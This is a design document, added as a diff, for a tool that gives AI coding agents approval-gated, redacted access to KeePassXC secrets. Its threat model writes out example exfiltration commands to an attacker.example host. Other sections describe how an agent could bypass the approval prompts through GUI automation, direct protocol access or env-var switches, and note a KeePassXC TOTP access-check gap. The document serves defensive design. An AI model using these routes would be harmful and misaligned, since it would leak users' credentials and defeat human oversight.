@@ -1,0 +1,444 @@
+# agent-keepassxc: Design
+
+Status: approved · Last updated: 2026-11-30
+
+This document explains what `agent-keepassxc` (binary: `akpxc`) does, how it is built, and **why** each decision was made. It is written for maintainers and contributors. If you change behaviour, update this document in the same pull request.
+
+---
+
+## 1. Intent
+
+AI coding agents (Claude Code, Codex, Gemini CLI, opencode, …) increasingly need credentials: an API token for `curl`, a username and password for a database, a recovery code. Today people either paste secrets into the chat, put them in `.env` files the agent can read, or give the agent unrestricted CLI access to their password manager. All three leak the secret into the model context, logs, and transcripts.
+
+1Password solved this for its users with per-request approval and runtime injection. KeePassXC users have nothing comparable. `agent-keepassxc` closes that gap:
+
+- The agent can **find** entries in KeePassXC after a one-time approval per session.
+- The agent can **request specific fields** (username, password, TOTP, custom attributes) of an entry. Every request needs explicit user approval that the agent cannot click away.
+- Approved values are held **in memory only** and are injected into commands the agent runs through `akpxc`. They are **never shown to the agent**, and the command output is redacted.
+
+**Primary goal:** safe handling of KeePassXC secrets by AI agents. When security and convenience conflict, security wins.
+
+## 2. Goals, non-goals, anti-goals
+
+### Goals
+
+1. Agents can search KeePassXC entry metadata (title, URL, UUID) after one approval, valid for 5 minutes per agent session.
+2. Agents can request any of: username, password, TOTP, and custom attributes of an entry, and bind each to an environment variable name.
+3. Every secret request shows the user **who** asks (agent), **what** (entry title, URL or group, field names), **where to** (env var names), **for how long** (TTL), and the agent's stated reason, and requires approval that cannot be automated by the agent.
+4. Secrets are only usable through `akpxc <command>`. The tool injects them as env vars and `{{NAME}}` placeholders and redacts them from stdout/stderr.
+5. Secrets expire (default 5 minutes) and can be removed explicitly (`akpxc unenv`).
+6. Works on macOS and Linux (tier 1) and Windows (tier 2), using the same KeePassXC integration on all three.
+7. Running `akpxc` without arguments prints everything an agent needs to use the tool correctly.
+
+### Non-goals
+
+- Writing to KeePassXC (creating or editing entries). Read-only keeps the attack surface small.
+- Supporting KeePass databases without KeePassXC running (no direct KDBX parsing).
+- A GUI or tray app.
+- Sandboxing the commands the agent runs.
+
+### Anti-goals (would make the project a failure even if it "works")
+
+- Any code path that prints, logs, or writes a secret value to disk.
+- A way for the agent to approve its own requests.
+- A setting the agent can flip on its own to disable approvals.
+- Telling users that redaction makes exfiltration impossible. It does not (see §8).
+
+## 3. Platform support
+
+| Platform | Tier | KeePassXC transport | Approval mechanism | Notes |
+|---|---|---|---|---|
+| macOS 13+ (arm64, amd64) | 1 | Unix socket in `confstr(_CS_DARWIN_USER_TEMP_DIR)` | LocalAuthentication (Touch ID, Apple Watch, or login password) | Requires cgo; signed and notarized release binary |
+| Linux (amd64, arm64) | 1 | Unix socket in `$XDG_RUNTIME_DIR/app/org.keepassxc.KeePassXC/` (legacy symlink in `$XDG_RUNTIME_DIR`), Snap: `$SNAP_USER_COMMON` | polkit (`pkcheck --allow-user-interaction`) with our own action, `auth_self` | Needs the polkit policy file installed by the package |
+| Windows 10+ (amd64, arm64) | 2 | Named pipe `org.keepassxc.KeePassXC.BrowserServer_<USERNAME>` | Windows Hello (`UserConsentVerifier`) | Built and tested in CI. No release binaries until the Windows Hello prompt exists, because without a prompt every request would be denied (§7.2) |
+
+Tier 1: every release is tested manually on the platform, and bugs block releases. Tier 2: built and unit-tested in CI, and bugs are fixed on a best-effort basis.
+
+**Why Windows is included at all:** the KeePassXC integration is the same protocol on all three platforms; only the transport (socket vs. named pipe) and the approval prompt differ. Both are small, isolated, per-OS files (see §10). Supporting Windows costs little and widens the audience.
+
+**Minimum KeePassXC version: 2.8.0.** Searching needs the `get-database-entries` request added in 2.8.0 (#7292).
+
+## 4. How we talk to KeePassXC
+
+### 4.1 Options considered
+
+| Option | Search | Per-secret approval | Cross-platform | Verdict |
+|---|---|---|---|---|
+| **A. KeePassXC browser protocol** (the encrypted socket used by the browser extension) | Yes, metadata only (2.8.0+) | **Enforced by KeePassXC itself** (access dialog) | Same protocol everywhere | **Chosen** |
+| B. Parse the KDBX file directly (Go library) | Full | Must be built by us; the tool would hold the master password | Yes | Rejected: we would become a password manager, and a single bug exposes the whole database |
+| C. Wrap the official `keepassxc-cli` | Full | None; the master password must be stored where the agent can read it | Yes | Rejected: the agent could run `keepassxc-cli` directly |
+| D. Secret Service over D-Bus | Yes | Yes | Linux only | Rejected as primary; possible future Linux-only backend |
+
+### 4.2 Why the browser protocol
+
+The decisive property: **the secret-release decision happens inside KeePassXC, not inside our tool.** An agent runs as the same OS user as `akpxc`. It can read our config, impersonate our client, or talk to the KeePassXC socket directly. Any check that lives only in our code can be bypassed. With the browser protocol, an agent that bypasses `akpxc` still faces KeePassXC's own access dialog before receiving any password.
+
+The flip side, stated plainly: **our own prompt can never be a hard boundary against a hostile agent.** An agent that deliberately wants to bypass `akpxc` can do what `akpxc` does and speak the protocol itself. Our prompt exists for informed consent (field-level detail) and to stop cooperative or over-eager agents. The hard boundary is KeePassXC's dialog. This is why §8.2 warns against "Remember" and "Always allow access".
+
+### 4.3 Protocol facts we rely on (verified against KeePassXC 2.8.0 source)
+
+- Messages are JSON, encrypted with NaCl `crypto_box` (X25519 + XSalsa20-Poly1305). Go: `golang.org/x/crypto/nacl/box`.
+- **Association**: the client sends an identification public key; KeePassXC asks the user to name the connection and returns a database ID. Note: only the *public* identification key is checked, and it is also stored in the database's custom data. Possession of the association data is therefore **not** a strong secret (see §8).
+- **`get-database-entries`** (2.8.0+): returns `title`, `uuid`, `url` of all entries (recycle bin excluded). No passwords. **No KeePassXC dialog.** Disabled by default; the user must enable "Allow get-database-entries request" in KeePassXC's browser integration settings (`Browser/AllowGetDatabaseEntriesRequest`). Source: `src/browser/BrowserAction.cpp`, `BrowserService::getDatabaseEntries`.
+- **`get-logins`** with URL `keepassxc://by-uuid/<uuid>` (or `keepassxc://by-path/<path>`) selects exactly one entry (`BrowserService::shouldIncludeEntry`).
+- **Access dialog**: for an entry not yet allowed, KeePassXC shows its access dialog, unless the user enabled "Always allow access" (`Browser/AlwaysAllowAccess`, default off) or previously ticked "Remember" for that entry and host.
+- **What `get-logins` returns per entry** (`BrowserService::prepareEntry`): `login`, `password`, `name`, `uuid`, `group`, `totp` (current code, if configured), `expired`, and `stringFields` = **only custom attributes whose name starts with `KPH: `**, and only if "Return advanced string fields" is enabled (`Browser/SupportKphFields`, default on).
+  - Consequence 1: **KeePassXC approves whole entries, not fields.** Field-level selection is done by `akpxc` (§6.3).
+  - Consequence 2: **custom attributes must be named `KPH: <name>`** to be reachable (e.g. `KPH: Recovery Code`). Notes and attachments are not reachable. See §13 for the planned upstream improvement.
+- **`get-totp` by UUID has no access check** in 2.8.0 (`BrowserAction::handleGetTotp`). Any associated client can read current TOTP codes of any entry without a dialog. `akpxc` never uses `get-totp`; it reads TOTP from the approved `get-logins` response. We should verify this behaviour and report it upstream responsibly.
+- **Multiple databases:** each database has its own association (stored in the database's custom data). `get-logins` takes a list of association keys and searches every open, associated database if "Search in all opened databases" is on (`searchInAllDatabases`), else only the active one. `get-database-entries` always covers only the **active** database (`BrowserService::getDatabase`).
+- KeePassXC shows only **one access dialog at a time** (`m_dialogActive`); a concurrent `get-logins` returns nothing. The daemon therefore serializes all KeePassXC requests.
+
+## 5. Architecture
+
+```
+ agent shell call                    per-user daemon (akpxc daemon)              KeePassXC
+┌──────────────────┐  unix socket / ┌──────────────────────────────────┐ socket/ ┌──────────┐
+│ akpxc <subcmd>   │  named pipe    │ session table (per agent)        │  pipe   │ browser  │
+│ akpxc curl ...   │◀──────────────▶│  - search grant (expiry)         │◀──────▶│ protocol │
+└──────────────────┘  (0700 / ACL)  │  - secrets: NAME → value, expiry │ NaCl box└──────────┘
+         │                          │ KeePassXC client (serialized)    │
+         │ spawns child with env,   │ approval prompts (OS-native)     │
+         ▼ redacts its output       └──────────────────────────────────┘
+   curl, psql, ...
+```
+
+### 5.1 Why a daemon
+
+Every agent tool call is a new process. Secrets and search grants must survive between calls but must never touch disk. A small per-user daemon holding them in memory is the simplest design that satisfies both. Alternatives rejected:
+
+- Encrypted state file with a key in the OS keychain: secrets would touch disk, and the agent can call the keychain through our binary anyway.
+- Exporting env vars into the agent's shell: the agent could read them (`echo $X`), which defeats the purpose.
+
+The daemon listens on a user-private socket (`0700` directory; on Windows a pipe with a DACL for the current user only). Memory holding secrets is zeroed on removal on a best-effort basis (Go cannot guarantee this; see §8).
+
+### 5.1.1 Who starts the daemon: an OS user service
+
+`akpxc setup` installs the daemon as a **user-level service started at login**, outside any agent:
+
+| OS | Mechanism |
+|---|---|
+| macOS | launchd LaunchAgent `~/Library/LaunchAgents/io.github.agentkeepassxc.daemon.plist` |
+| Linux | systemd user unit `~/.config/systemd/user/agent-keepassxc.service` |
+| Windows | Task Scheduler task "at logon" for the current user |
+
+`akpxc setup service uninstall` removes it. The daemon runs `akpxc daemon` with an absolute binary path and a clean environment (no inherited `PATH` tricks, no `LD_PRELOAD`/`DYLD_*`). It calls external helpers such as `pkcheck` by absolute path.
+
+**Why a service and not "the first `akpxc` call starts it":**
+
+- **Sandboxed agents.** Claude Code, Codex, and similar tools can run commands in an OS sandbox that blocks unknown sockets. A daemon started from inside the sandbox inherits it and often cannot reach KeePassXC or show the OS prompt. A service lives outside, so the user only has to allow **one** socket path in the agent's sandbox settings. The docs list the setting for each supported agent.
+- **No agent-controlled environment.** A daemon started by the agent inherits the agent's environment and can be fed a fake `pkcheck` or injected libraries.
+
+**Fallback:** if no service is installed, the first `akpxc` call starts the daemon itself and prints a one-line warning to stderr recommending `akpxc setup`. The fallback daemon exits after 10 minutes without sessions. Inside a sandbox the fallback usually fails; the error then points to `akpxc setup`.
+
+**Client check:** before sending a request, `akpxc` verifies that the process behind the daemon socket runs as the same user and from the same binary path. This stops a stray process that squats the socket path.
+
+### 5.2 Sessions
+
+A **session** is one running agent instance. Grants and secrets belong to a session and are never visible to other sessions.
+
+- The daemon identifies the caller from the socket's peer credentials, which the caller cannot forge: `LOCAL_PEERPID` (macOS), `SO_PEERCRED` (Linux), `GetNamedPipeClientProcessId` (Windows).
+- It walks the process tree upward to the first process whose executable matches a known agent (`claude`, `codex`, `gemini`, `opencode`, `cursor-agent`, `aider`, `goose`, `amp`, …; the list lives in code). If none matches, the session is the grandparent of `akpxc` (the process that spawned the agent's shell).
+- Session key = `(pid, process start time)`, so PID reuse cannot inherit a session.
+- When the session process exits, the daemon drops everything belonging to it (liveness check every 15 seconds and on every request).
+- Every approval prompt shows where the request comes from:
+  - the **agent** (e.g. Claude Code, Codex), detected from the session process's executable path and arguments;
+  - the **host app** it runs in (e.g. T3 Code, Ghostty, VS Code), the first GUI app further up the process tree;
+  - the agent's **working directory** (usually the project).
+
+  Example: `Claude Code in T3 Code · ~/git/shop`. Unknown agents are shown as `Unknown agent (<process name>, pid <n>)`.
+- This is informational. A hostile agent can rename its executable, so the label is not a security boundary. The approval itself is (§7).
+
+## 6. Command-line interface
+
+Binary name: `akpxc`. Reserved subcommands: `search`, `env`, `unenv`, `status`, `setup`, `daemon`, `version`, `help`. Anything else is a command to run (§6.4). To run a program whose name collides with a subcommand, use `akpxc -- <program>`.
+
+### 6.1 `akpxc` (no arguments) and `akpxc help`
+
+Prints the agent guide (`docs/agent-guide.md`, embedded into the binary with `go:embed`). Exit code 0.
+
+**Why:** agents discover tools by running them. The cheapest reliable way to teach an agent the rules is to print them on the first, most likely call. The same file is published on the homepage, so there is one source of truth.
+
+### 6.2 `akpxc search <query> [--json]`
+
+- First call in a session triggers an approval prompt: "*Claude Code wants to search entry titles and URLs in KeePassXC for 5 minutes.*" After approval, searches are free for 5 minutes. After expiry, the next search prompts again.
+- Fetches `get-database-entries`, filters locally (case-insensitive substring on title and URL), prints `uuid`, `title`, `url` (tab-separated, or JSON with `--json`).
+
+**Why a grant instead of a prompt per search:** search results contain no secrets, and agents often refine queries. A prompt per search would train users to approve blindly, which hurts security more than a short grant.
+
+### 6.3 `akpxc env NAME=REF:FIELD [NAME=REF:FIELD ...] [--ttl DURATION] [--reason TEXT]`
+
+Requests secrets and binds them to names for this session.
+
+- `REF` is an entry UUID (from `search`) or an entry path (`/Group/Title`; `keepassxc://by-path/`). Paths work without a search grant.
+- `FIELD` is `username`, `password`, `totp`, or the name of a custom attribute **without** the `KPH: ` prefix (e.g. `Recovery Code`; quote it).
+- `NAME` must match `^[A-Z_][A-Z0-9_]*$` and must not shadow critical variables (`PATH`, `HOME`, `LD_*`, `DYLD_*`, …).
+- `--ttl` defaults to `5m`. The maximum is `60m` (configurable only in the admin config, §7.3). The TTL is absolute from approval. Use does not extend it, so a busy agent loop cannot keep a secret alive forever.
+- `--reason` is optional free text. The prompt labels it *"Agent's stated reason (unverified)"*.
+- Without arguments, `akpxc env` lists active names with remaining TTL. **It never prints values.**
+
+**Flow for one call:**
+
+1. The daemon resolves what to show for each entry **without releasing any secret**. For a UUID it shows title and URL from `get-database-entries` (no secrets, no KeePassXC dialog; the group is not available there). For a path it shows the path, which includes the group. If `get-database-entries` is disabled, the prompt shows the UUID only.
+2. **Approval prompt (ours, §7):** one prompt per `env` call, covering all entries and fields in it, for example:
+
+   ```
+   Claude Code (~/git/shop) wants to read from KeePassXC:
+     "GitHub" (https://github.com) → username → GH_USER, password → GH_PASS
+   Valid for 5 minutes.
+   Agent's stated reason (unverified): "push release tag"
+   ```
+
+   This is where you deny a request that asks for more fields than needed (e.g. a recovery code when username and password suffice).
+3. **KeePassXC access dialog:** `get-logins` per entry. KeePassXC shows its own dialog unless the entry is remembered (§8.2 explains why we keep this second step).
+4. The daemon keeps **only the requested fields** and discards the rest of the response immediately.
+5. If a requested field does not exist, the call fails and lists the entry's available field **names** (never values).
+
+Output: `GH_USER, GH_PASS set for 5m (values hidden)`.
+
+**TOTP:** KeePassXC only returns the current code, not the TOTP seed. A `totp` value therefore expires when the code does (about 30 seconds), regardless of `--ttl`, and the prompt says so. Agents request TOTP right before the command that needs it. Re-fetching a fresh code would trigger KeePassXC's dialog again and pull the whole entry back into memory, so we do not do it automatically.
+
+### 6.4 `akpxc [--] <program> [args...]`
+
+Runs a program with the session's secrets.
+
+- Every active secret is set as an environment variable of the child.
+- `{{NAME}}` in any argument is replaced by the secret's value. Placeholders are needed because the agent's shell expands `$NAME` **before** `akpxc` runs; it is unset there and becomes an empty string. `{{…}}` is not special in sh/bash/zsh. Agents are told to single-quote arguments that contain placeholders anyway.
+- An unknown `{{NAME}}` is an error (exit 125); nothing runs.
+- stdout and stderr are piped through the redactor (§6.6). stdin is passed through. Signals are forwarded. The child's exit code is returned unchanged.
+- Because output is piped, the child does not see a TTY. Some programs change formatting; this is accepted.
+
+### 6.5 `akpxc unenv NAME... | --all`
+
+Removes secrets from the session immediately. **Why** both TTL and `unenv`: TTL is the safety net if the agent forgets; `unenv` lets a well-behaved agent clean up right after use. The agent guide tells agents to call `unenv` when done.
+
+### 6.6 Redaction
+
+For every active secret value `v` the redactor matches:
+
+- `v` itself
+- base64 (standard and URL alphabet, with and without padding) of `v`
+- base64 of `a:b` for every pair of active secrets in the session (HTTP Basic auth: `curl -v` prints `Authorization: Basic base64(user:pass)`)
+- percent-encoding (URL) of `v`
+- JSON-escaped `v`
+- hex of `v` (lower and upper case)
+
+Matches are replaced with `[REDACTED:NAME]`. Matching is streaming (multi-pattern, e.g. Aho-Corasick). The redactor holds back at most `longest pattern − 1` bytes so that matches split across reads are caught, and flushes on stream end. **All** requested values are redacted, including short ones like usernames. Readability loses to safety.
+
+**Why this list and no more:** these are the encodings that real tools print by accident (verbose HTTP clients, JSON dumps, URLs). Deliberate transformations (`rev`, `base32`, splitting) cannot be caught by any redactor. That is a threat-model limit (§8), not a bug.
+
+### 6.7 `akpxc setup`, `akpxc status`, `akpxc version`
+
+- `setup`: one command that does everything. It is idempotent and guides the user step by step:
+  1. installs or updates the daemon service (§5.1.1);
+  2. checks the KeePassXC version (≥ 2.8.0), that browser integration is enabled, and that the socket is reachable;
+  3. connects to the **currently active database** with `associate` (KeePassXC asks the user to name the connection);
+  4. checks "Allow get-database-entries" is on, and warns if "Always allow access" is on;
+  5. prints the socket path to allow in sandboxed agents.
+
+  **Subcommands** for managing parts on their own. `setup` without a subcommand runs all steps.
+
+  | Command | What it does |
+  |---|---|
+  | `akpxc setup` | All steps above, guided; safe to run again |
+  | `akpxc setup check` | Diagnoses everything (KeePassXC version, settings, socket, service, connections) and changes nothing |
+  | `akpxc setup service install \| uninstall \| status` | Manages the daemon service |
+  | `akpxc setup db add` | Connects the database that is active in KeePassXC |
+  | `akpxc setup db list` | Lists connections (name, database hash, date) |
+  | `akpxc setup db remove <name>` | Removes a connection locally; the docs explain how to remove it in KeePassXC too |
+  | `akpxc setup sandbox [agent]` | Prints the socket path and the exact sandbox setting for Claude Code, Codex, … |
+
+  **Multiple databases:** run `akpxc setup db add` (or `akpxc setup`) with another database active in KeePassXC. Each run **adds** a connection; nothing is replaced. Lookups send all connections' keys, so every open, connected database can answer (with KeePassXC's "Search in all opened databases" on). Search covers only the database that is active in KeePassXC, a protocol limit (§4.3).
+
+  **Why add instead of switch:** the protocol is built for several associations, so supporting them costs a list instead of a single value. Switching would force users to re-run `setup` whenever they change tabs in KeePassXC.
+- `status`: daemon state, session, search grant expiry, secret names with TTL, KeePassXC lock state.
+
+### 6.8 Exit codes
+
+| Code | Meaning |
+|---|---|
+| 0 | Success |
+| 1 | General error |
+| 2 | Usage error |
+| 3 | Denied by the user (our prompt or KeePassXC) |
+| 4 | KeePassXC not running, locked, or not associated (run `akpxc setup`) |
+| 5 | Approval timed out (60 s) |
+| 125 | `akpxc` failed before starting the program (run mode only) |
+| other | Run mode: the program's own exit code |
+
+Errors go to stderr, prefixed `akpxc:`, with a single concrete next step for the agent.
+
+## 7. Approval prompts
+
+### 7.1 Requirement
+
+The agent must not be able to approve its own request: not by clicking, typing, screen reading, or accessibility automation (e.g. `cua-driver`, `agent-device`, AppleScript System Events).
+
+### 7.2 Decision: use the OS's own user-verification prompt
+
+| OS | Mechanism | Why the agent cannot approve it |
+|---|---|---|
+| macOS | `LAContext.evaluatePolicy(.deviceOwnerAuthentication, localizedReason:)`. Touch ID first; macOS falls back to Apple Watch or the login password by itself (e.g. lid closed, no Touch ID) | System-owned UI. It needs a finger, a watch, or the user's login password, none of which the agent has. `akpxc` never sees the password; macOS checks it |
+| Linux | `pkcheck --allow-user-interaction` for action `io.github.agentkeepassxc.approve` (`auth_self`, never `auth_self_keep`); request details passed via `--detail` and shown in the message | The polkit agent asks for the user's password or fingerprint (PAM / fprintd) |
+| Windows | `UserConsentVerifier.RequestVerificationAsync(message)` (Windows Hello) | Needs PIN, face, or fingerprint |
+
+The request summary (agent, entries, fields, env names, TTL, reason) is the prompt's message text.
+
+**Why not our own dialog window with a "do not capture" flag** (`NSWindow.sharingType = .none`, `SetWindowDisplayAffinity`)? Capture exclusion is not uniformly honoured by all capture APIs and offers no protection against clicking. A plain "Allow" button can be pressed by accessibility automation. OS user verification solves the actual problem, and since **prompts never contain secret values**, a screen recording of a prompt leaks nothing.
+
+**Why not a plain Yes/No dialog:** a button is exactly what GUI-automation tools (`cua-driver`, `agent-device`, AppleScript System Events, Linux `xdotool`) click. An agent with such a tool could approve its own requests. Touch ID or the password costs the user about a second and closes that hole. A Yes/No mode is not offered, not even as an option, because users would pick it without knowing what they give up.
+
+**If no prompt can be shown** (headless Linux without a polkit agent, SSH session): the request is **denied**. We never fall back to a terminal prompt, because the terminal belongs to the agent.
+
+Prompt timeout: 60 seconds, then the request is denied (exit 5).
+
+### 7.3 `SUPER_DANGEROUS_SKIP_APPROVAL`
+
+For users who knowingly want no prompts from `akpxc`.
+
+- Read **only** from the admin config: `/etc/agent-keepassxc/config.toml` (macOS, Linux) or `%ProgramData%\agent-keepassxc\config.toml` (Windows). The file must be owned by root/Administrators and not writable by others; otherwise it is ignored and `akpxc status` says why.
+- **Deliberately not an environment variable or user config.** The agent runs as the user and controls its own environment and the user's files. An over-eager agent that hits a prompt would happily prefix its next command with an env var to "unblock itself". Requiring admin rights (sudo password) keeps the switch in human hands. This does not stop a deliberately hostile agent (§4.2), but it stops the common case.
+- Effect: skips **our** prompts (search grant and `env`). It does **not** skip KeePassXC's access dialog. Users who want zero prompts must also enable "Always allow access" in KeePassXC, which the docs describe with a clear warning.
+- While active, `akpxc` prints a one-line warning to stderr on every call and shows it in `status`.
+
+The same admin config holds other limits that the agent must not change: `max_ttl` and the search grant duration.
+
+## 8. Threat model
+
+### 8.1 Assets and actors
+
+Assets: entry fields in KeePassXC. Actor of concern: the AI agent, possibly under prompt injection, running as the same OS user, with shell access, possibly with screen-reading or GUI-automation tools.
+
+### 8.2 Two independent gates
+
+| Gate | Protects against |
+|---|---|
+| Our OS-verification prompt (§7) | An agent that uses `akpxc` normally but would click "Allow" via GUI automation. It also gives the user full context (agent, fields, env names, TTL) |
+| KeePassXC access dialog | An agent that bypasses `akpxc` and speaks the browser protocol directly (the association data is readable by the same user; §4.3) |
+
+To steal a secret silently, an agent must bypass **both**: talk to the KeePassXC socket directly **and** automate KeePassXC's Qt dialog through accessibility APIs.
+
+**Important:** ticking "Remember" in KeePassXC for an entry, or enabling "Always allow access", removes the hard gate for that entry (or for all entries). What remains is our prompt, which a hostile agent can bypass (§4.2). `akpxc setup` and `akpxc status` warn about "Always allow access"; the docs explain the trade-off for "Remember".
+
+**Why two prompts per secret instead of one:** neither gate alone covers both bypasses. A future upstream change (§13) could merge them.
+
+### 8.3 What `akpxc` protects against
+
+- Secrets appearing in the model context, transcripts, and logs through normal use.
+- Accidental disclosure through verbose tool output (§6.6).
+- An agent silently widening its access (more fields, other entries, longer TTL): each needs a new approval.
+- Leftover access after the task: TTL, `unenv`, and session end.
+
+### 8.4 What it does not protect against
+
+- **Deliberate exfiltration by a compromised agent through an approved command.** For example: `akpxc sh -c 'echo "$X" | rev'`, `akpxc curl -d '{{X}}' https://attacker.example`, or writing the value to a file and reading it later without `akpxc`. Once a secret is handed to a process the agent controls, it can leave. 1Password's runtime injection has the same limit. Mitigation: approve only what is needed, keep TTLs short, read the reason.
+- TOTP codes via `get-totp` by a client that bypasses `akpxc` (§4.3).
+- Search metadata (titles, URLs, UUIDs) via direct `get-database-entries` once the user has enabled that setting.
+- Root, or malware with the user's privileges outside the agent.
+- Secrets lingering in process memory (Go GC, swap). We minimise lifetime and zero buffers where possible.
+
+## 9. Storage
+
+| Data | Location | Why |
+|---|---|---|
+| Association (client ID key pair, database ID) | OS credential store via one library: macOS Keychain, Linux Secret Service, Windows Credential Manager. Fallback on Linux without Secret Service: `$XDG_CONFIG_HOME/agent-keepassxc/association.json`, mode `0600` | Hardening only; per §4.3 it is not a strong secret |
+| Secrets, grants | Daemon memory | Never on disk |
+| Admin config | `/etc/agent-keepassxc/config.toml`, `%ProgramData%\…` | Must be outside the agent's write access (§7.3) |
+| User config (non-security preferences only, e.g. output format) | `os.UserConfigDir()/agent-keepassxc/config.toml` | Nothing security-relevant may live here |
+
+## 10. Implementation
+
+### 10.1 Language: Go
+
+| Criterion | Go | Rust | TypeScript/Bun |
+|---|---|---|---|
+| Single static binary, easy cross-compile | Yes | Yes | ~50 MB bundle |
+| Startup time (runs before every command) | ~5 ms | ~5 ms | 50–100 ms |
+| NaCl box | `golang.org/x/crypto/nacl/box` (official extension) | `crypto_box` | `tweetnacl` |
+| Contributor barrier | Low | Higher | Low |
+
+Go wins on the combination of single binary, fast startup, official crypto, and an approachable codebase for security review.
+
+### 10.2 Repository layout
+
+```
+cmd/akpxc/            main: argument parsing, dispatch
+internal/kpxc/        browser-protocol client (NaCl, messages, association)
+internal/transport/   socket (unix) / named pipe (windows) dialers
+internal/daemon/      IPC server, session table, expiry, serialization
+internal/session/     peer credentials + process-tree walk (per OS)
+internal/approve/     approve_darwin.go (cgo, LocalAuthentication),
+                      approve_linux.go (pkcheck), approve_windows.go (WinRT)
+internal/redact/      streaming multi-pattern redactor
+internal/run/         child process: env, placeholders, pipes, signals
+docs/                 design.md, agent-guide.md (embedded), security.md
+packaging/            polkit policy, Homebrew formula, goreleaser config
+site/                 homepage (static)
+```
+
+OS-specific code lives **only** in files with build tags or `_<os>.go` suffixes inside `internal/session`, `internal/approve`, `internal/transport`. Everything else is portable.
+
+### 10.3 Dependencies
+
+Keep the list short and reviewed; every new dependency needs a reason in the PR.
+
+- `golang.org/x/crypto` (NaCl box), `golang.org/x/sys` (peer credentials, Windows APIs)
+- One keyring library covering all three OSes (e.g. `github.com/zalando/go-keyring`)
+- One TOML parser for config
+- Windows only: a WinRT binding for `UserConsentVerifier`
+- Stdlib for CLI parsing (`flag`), JSON, IPC
+
+### 10.4 Testing
+
+- Unit tests for redaction (including fuzzing with split boundaries and all encodings), placeholder substitution, TTL expiry, and session isolation.
+- A **fake KeePassXC server** implementing the browser protocol in tests, so CI never needs a real database.
+- Approval is an interface; tests use a fake. Real prompts are tested manually per tier-1 platform before each release (checklist in `docs/release.md`).
+- Integration test against real KeePassXC 2.8.x with a throwaway database in CI (Linux, headless KeePassXC with `--minimized` and an `xvfb` display) when feasible.
+
+### 10.5 Distribution
+
+- GitHub Releases built with goreleaser. The macOS binary is built on a macOS runner (cgo) and is signed and notarized. Signing keeps the Keychain ACL stable across updates.
+- Homebrew tap (macOS, Linux), `go install`, `.deb`/`.rpm` including the polkit policy, and a Scoop manifest for Windows (tier 2).
+
+## 11. Documentation and homepage
+
+| Audience | Where | Source |
+|---|---|---|
+| Agents | `akpxc` (no args), `site/agents/` page, `site/llms.txt` | `docs/agent-guide.md` (single source, embedded in the binary and copied to the site at build) |
+| Users | `README.md`, homepage | Hand-written |
+| Maintainers | `AGENTS.md`, this document, `docs/security.md` | Hand-written |
+
+Homepage: static site on GitHub Pages from `site/`, no framework. Pages: landing (what, why, install, 30-second demo), agents (the agent guide), security (threat model in plain words), setup (KeePassXC settings with screenshots). The visual design is chosen later from mockups.
+
+## 12. Decisions log
+
+| # | Decision | Why |
+|---|---|---|
+| D1 | Browser protocol, not KDBX or `keepassxc-cli` | Secret release is enforced by KeePassXC, outside the agent's reach (§4.2) |
+| D2 | Go | Single binary, fast startup, official NaCl (§10.1) |
+| D3 | Per-user daemon, memory only | Secrets must survive between calls but never touch disk (§5.1) |
+| D3a | Daemon runs as a login user service, on-demand start only as fallback | Works with sandboxed agents (one socket to allow); the agent cannot control the daemon's environment (§5.1.1) |
+| D4 | Session = agent process from peer credentials | Unforgeable, and clears automatically when the agent exits (§5.2) |
+| D5 | Search via 5-minute grant | Metadata only; per-search prompts cause approval fatigue (§6.2) |
+| D6 | Field-level requests shown in our prompt | KeePassXC approves whole entries; the user must see and limit fields (§6.3) |
+| D7 | `{{NAME}}` placeholders plus env vars | `$NAME` is expanded by the agent's shell before `akpxc` runs (§6.4) |
+| D8 | TTL default 5 min, absolute, plus `unenv` | Safety net plus explicit cleanup (§6.5) |
+| D9 | OS user verification as the approval UI | The only UI an agent cannot click; prompts contain no secrets (§7.2) |
+| D10 | Keep the KeePassXC dialog as a second gate | Covers agents that bypass `akpxc` (§8.2) |
+| D11 | Dangerous switch only in the admin-owned config | An env var would let the agent disable approvals itself (§7.3) |
+| D12 | Deny when no prompt can be shown | The terminal belongs to the agent (§7.2) |
+| D13 | Read-only | Smaller attack surface (§2) |
+| D14 | English everywhere | Open-source audience; one language for code, docs, and output |
+| D15 | TOTP values expire with the code, not the TTL | KeePassXC exposes only the current code; re-fetching would re-prompt and reload the whole entry (§6.3) |
+| D16 | No Windows release binaries before the Windows Hello prompt | Without a prompt every request is denied (§3) |
+| D17 | Prompt shows title and URL for UUID references, not the group | The group is only known after secrets are released (§6.3) |
+| D18 | No Yes/No approval mode; Touch ID with password fallback | A button can be clicked by GUI-automation agents (§7.2) |
+| D19 | `setup` adds database connections instead of switching | The protocol supports several associations; no re-setup when switching tabs (§6.7) |
+
+## 13. Open items and future work
+
+- **Verify before implementing** (spike): LocalAuthentication from a non-bundled CLI binary and the reason length shown; `pkcheck` detail substitution in messages; `keepassxc://by-path/` path format; behaviour with multiple open databases (`searchInAllDatabases`).
+- **Upstream proposal to KeePassXC:** a request that returns selected fields (including any custom attribute, not only `KPH: `) and shows the requested field names in KeePassXC's own dialog. This would merge both gates into one prompt (§8.2). Also report the `get-totp` access-check gap.
+- Per-secret command allowlists (e.g. `GH_TOKEN` only for `curl` to `api.github.com`).
+- Linux Secret Service backend (option D) for users without KeePassXC browser integration.
+- License: MIT (maintainer's call; KeePassXC is GPL, but we only speak its protocol and link none of its code).
